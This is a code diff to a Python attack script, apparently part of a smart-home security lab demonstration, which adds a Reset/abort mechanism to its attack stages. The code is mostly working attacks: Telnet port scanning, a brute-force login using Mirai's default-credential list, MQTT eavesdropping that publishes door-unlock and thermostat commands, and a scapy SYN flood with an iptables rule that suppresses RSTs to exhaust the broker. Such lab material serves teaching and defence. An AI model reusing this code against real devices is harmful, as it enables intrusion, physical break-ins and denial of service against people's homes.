@@ -18,6 +18,7 @@ import os
 import random
 import re
 import socket
+import subprocess
 import sys
 import threading
 import time
@@ -29,7 +30,23 @@ SELF_IP = "172.30.0.66"
 HUB = "172.30.0.10"
 _udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
 _busy = threading.Lock()
+STOP = threading.Event()  # set by POST /stop (the presentation's Reset) to abort a running stage
 loot = {}  # what the attacker has learned so far
+
+
+class Aborted(Exception):
+    pass
+
+
+def pause(seconds):
+    """sleep that wakes up immediately when Reset is pressed"""
+    if STOP.wait(seconds):
+        raise Aborted
+
+
+def check():
+    if STOP.is_set():
+        raise Aborted
 
 
 def guard(ip):
@@ -68,6 +85,7 @@ def recon():
         if ip in (SELF_IP, "172.30.0.5"):
             continue
         guard(ip)
+        check()
         for p in PORTS:
             t = threading.Thread(target=probe, args=(ip, p))
             t.start()
@@ -81,7 +99,8 @@ def recon():
     for ip, ports in sorted(open_ports.items()):
         say("recon", f"{ip} open: {sorted(ports)}", "found", target=ip)
     loot["open"] = open_ports
-    telnet = [ip for ip, p in open_ports.items() if 23 in p]
+    telnet = sorted(ip for ip, p in open_ports.items() if 23 in p)
+    loot["telnet"] = telnet
     say("recon", f"Telnet exposed on: {telnet or 'nothing'}", "done")
     return open_ports
 
@@ -113,10 +132,21 @@ def _recv_until(s, token, timeout=3.0):
     return buf.decode(errors="replace")
 
 
-def bruteforce(target="172.30.0.23"):
+def bruteforce(target=None):
+    if target is None:
+        found = loot.get("telnet")
+        if found:
+            target = found[0]
+        else:
+            target = "172.30.0.23"
+            if "telnet" not in loot:
+                say("bruteforce", "no recon results in memory - targeting the camera seen in an earlier scan", "info")
+            else:
+                say("bruteforce", "recon found no Telnet host - trying the camera seen in an earlier scan", "info")
     guard(target)
     say("bruteforce", f"Telnet dictionary attack on {target}:23 using Mirai's default-credential list", "start", target=target)
     for user, pwd in MIRAI_CREDS:
+        check()
         try:
             s = socket.create_connection((target, 23), timeout=3)
         except OSError as e:
@@ -151,7 +181,7 @@ def bruteforce(target="172.30.0.23"):
             return None
         finally:
             s.close()
-        time.sleep(0.15)
+        pause(0.15)
     say("bruteforce", "dictionary exhausted - no luck", "done")
     return None
 
@@ -174,23 +204,26 @@ def hijack():
         say("hijack", f"broker unreachable ({e.__class__.__name__}) - blocked?", "blocked")
         return
     c.loop_start()
-    time.sleep(0.5)
-    c.subscribe("#")
-    say("hijack", "Subscribed to '#' - eavesdropping on the whole house for 6 s...", "info")
-    time.sleep(6)
-    topics = sorted({t for t, _ in seen})
-    if not seen:
-        say("hijack", "Nothing received - subscription was blocked", "blocked")
-    for t in topics:
-        last = [p for tt, p in seen if tt == t][-1]
-        say("hijack", f"captured  {t} = {last[:60]}", "found")
-    say("hijack", "Publishing  home/door/lock/set = UNLOCK", "info")
-    c.publish("home/door/lock/set", "UNLOCK")
-    c.publish("home/thermostat/set", "35")
-    time.sleep(1.5)
-    c.loop_stop()
-    c.disconnect()
-    say("hijack", "Door UNLOCK + thermostat 35 C sent", "done")
+    try:
+        pause(0.5)
+        c.subscribe("#")
+        say("hijack", "Subscribed to '#' - eavesdropping on the whole house for 6 s...", "info")
+        pause(6)
+        topics = sorted({t for t, _ in seen})
+        if not seen:
+            say("hijack", "Nothing received - subscription was blocked", "blocked")
+        for t in topics:
+            last = [p for tt, p in seen if tt == t][-1]
+            say("hijack", f"captured  {t} = {last[:60]}", "found")
+        check()
+        say("hijack", "Publishing  home/door/lock/set = UNLOCK", "info")
+        c.publish("home/door/lock/set", "UNLOCK")
+        c.publish("home/thermostat/set", "35")
+        pause(1.5)
+        say("hijack", "Door UNLOCK + thermostat 35 C sent", "done")
+    finally:
+        c.loop_stop()
+        c.disconnect()
 
 
 # ------------------------------------------------------------------------- 4. flood
@@ -198,37 +231,44 @@ def flood(target=HUB, port=1883, seconds=12, pps=2500):
     guard(target)
     from scapy.all import IP, TCP, conf  # noqa
 
-    say("flood", f"SYN flood -> {target}:{port} for {seconds}s (~{pps} pkt/s, rate-limited lab version)", "start", target=target)
+    say("flood", f"SYN flood -> {target}:{port} for {seconds}s (~{pps} SYN/s, rate-limited lab version)", "start", target=target)
+    # Our raw SYNs bypass the attacker's TCP stack, so when the broker answers SYN-ACK the attacker's
+    # kernel would reply RST and free the broker's half-open slot. Real flooders suppress (or spoof
+    # around) those RSTs so the victim keeps every half-open connection: we drop them at the source.
+    rst_rule = ["OUTPUT", "-p", "tcp", "--tcp-flags", "RST", "RST", "-d", target, "--dport", str(port), "-j", "DROP"]
+    subprocess.run(["iptables", "-I", *rst_rule], capture_output=True)
     s = conf.L3socket()
     sent, end = 0, time.time() + seconds
-    pkts = [bytes(IP(src=SELF_IP, dst=target) / TCP(sport=random.randint(1024, 65000), dport=port, flags="S",
-                                                    seq=random.randint(0, 2**32 - 1))) for _ in range(2000)]
-    from scapy.all import IP as _IP  # noqa
-    raw = [_IP(p) for p in pkts]
+    pkts = [IP(src=SELF_IP, dst=target) / TCP(sport=random.randint(1024, 65000), dport=port, flags="S",
+                                              seq=random.randint(0, 2**32 - 1)) for _ in range(2000)]
     last_report = time.time()
-    while time.time() < end:
-        t0 = time.time()
-        for p in raw[:pps // 10]:
-            s.send(p)
-            sent += 1
-        random.shuffle(raw)
-        dt = time.time() - t0
-        if dt < 0.1:
-            time.sleep(0.1 - dt)
-        if time.time() - last_report > 2:
-            say("flood", f"{sent} SYN packets sent", "info", sent=sent)
-            last_report = time.time()
-    s.close()
-    say("flood", f"done - {sent} packets", "done", sent=sent)
+    try:
+        while time.time() < end:
+            check()
+            t0 = time.time()
+            for p in pkts[:pps // 10]:
+                s.send(p)
+                sent += 1
+            random.shuffle(pkts)
+            dt = time.time() - t0
+            if dt < 0.1:
+                pause(0.1 - dt)
+            if time.time() - last_report > 2:
+                say("flood", f"{sent} SYN packets sent", "info", sent=sent)
+                last_report = time.time()
+        say("flood", f"done - {sent} packets", "done", sent=sent)
+    finally:
+        s.close()
+        subprocess.run(["iptables", "-D", *rst_rule], capture_output=True)
 
 
 def full():
     recon()
-    time.sleep(2)
+    pause(2)
     bruteforce()
-    time.sleep(2)
+    pause(2)
     hijack()
-    time.sleep(2)
+    pause(2)
     flood()
 
 
@@ -239,8 +279,11 @@ def run_locked(name):
     if not _busy.acquire(blocking=False):
         say(name, "another attack is still running - wait", "info")
         return
+    STOP.clear()
     try:
         ACTIONS[name]()
+    except Aborted:
+        say(name, "aborted by Reset", "done")
     except Exception as e:  # keep the API alive no matter what
         say(name, f"error: {e}", "error")
     finally:
@@ -258,12 +301,14 @@ class Api(BaseHTTPRequestHandler):
 
     def do_POST(self):
         name = self.path.strip("/")
+        if name == "stop":  # Reset: abort the running stage and forget everything looted
+            STOP.set()
+            loot.clear()
+            return self._reply(200, {"stopped": True})
         if name not in ACTIONS:
             return self._reply(404, {"error": "unknown attack"})
         threading.Thread(target=run_locked, args=(name,), daemon=True).start()
         self._reply(202, {"started": name})
-
-    do_GET = do_POST
 
     def log_message(self, *a):
         pass
